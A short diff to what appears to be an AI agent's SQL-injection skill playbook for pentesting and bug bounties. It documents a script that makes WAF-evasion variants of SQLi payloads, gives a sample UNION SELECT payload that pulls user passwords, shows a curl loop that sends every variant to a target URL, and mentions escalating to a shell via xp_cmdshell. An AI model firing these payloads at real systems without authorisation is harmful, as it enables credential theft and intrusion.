@@ -56,3 +56,9 @@ Adaptive SQL/NoSQL injection playbook: context detection, blind channels (boolea
 - Shell achieved via xp_cmdshell/OUTFILE → `skills/rce-anything` then `skills/infra-pentest`.
 - Admin session obtained → `skills/api-hacking` for internal API enumeration.
 - Report → `skills/bug-bounty-reporting`.
+
+## Scripts
+- `scripts/tamper_list_gen.py` — generates WAF tamper variants of a SQLi payload as a plain line-per-payload list (or JSON with `--json`), ready for sqlmap custom tamper wrappers or curl loops.
+  - Tampers: space2comment (`/**/`, double `/**//**/`), double URL-encode (`%2527`), unicode overlong (`%C0%A7` quote), alternating case, keyword substitutions (case variants, `||`/`&&`, `%53ELECT`-style hex escapes), plus combos (space2comment+case, space2comment+urlencode) and `--urlencode` to encode every output.
+  - Usage: `python3 scripts/tamper_list_gen.py "' UNION SELECT user,password FROM users-- -"` → ~18 variants; `curl` loop: `for p in $(python3 scripts/tamper_list_gen.py "$P" --urlencode); do curl -s --get --data-urlencode "q=$p" "$URL"; done` (urlencode mode already percent-encodes; use raw mode with `--data-urlencode`).
+  - Feed a list into a custom sqlmap tamper by reading the file and applying each as a transform, or use `--json` output for scripted drivers.
